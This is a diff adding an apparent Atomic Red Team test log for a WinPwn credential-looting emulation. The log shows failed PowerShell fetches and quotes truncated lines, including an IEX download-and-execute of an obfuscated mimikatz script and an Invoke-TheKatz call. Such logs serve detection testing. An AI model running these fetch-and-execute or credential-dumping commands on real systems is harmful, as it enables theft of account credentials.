@@ -1,0 +1,30 @@
+PathToAtomicsFolder = C:\AtomicRedTeam\atomics
+ 
+Executing test: T1078.003-6 WinPwn - Loot local Credentials - powerhell kittie
+Dumping Credentials output goes to .\Exploitation\Credentials.txt
+Exception calling "DownloadString" with "1" argument(s): "Could not find a part of the path 
+'C:\PowerSharpPack\master\PowerSharpBinaries\Invoke-Certify.ps1'."
+At line:4778 char:1
++ $Certify = (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_ ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : WebException
+ 
+Exception calling "DownloadString" with "1" argument(s): "Could not find a part of the path 
+'C:\Creds\master\obfuscatedps\mimi.ps1'."
+At line:861 char:5
++     IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_rep ...
++     ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : WebException
+ 
+Invoke-TheKatz : The term 'Invoke-TheKatz' is not recognized as the name of a cmdlet, function, script file, or 
+operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try 
+again.
+At line:867 char:11
++     }else{Invoke-TheKatz}
++           ~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (Invoke-TheKatz:String) [], CommandNotFoundException
+    + FullyQualifiedErrorId : CommandNotFoundException
+Exit code: 0
+Done executing test: T1078.003-6 WinPwn - Loot local Credentials - powerhell kittie
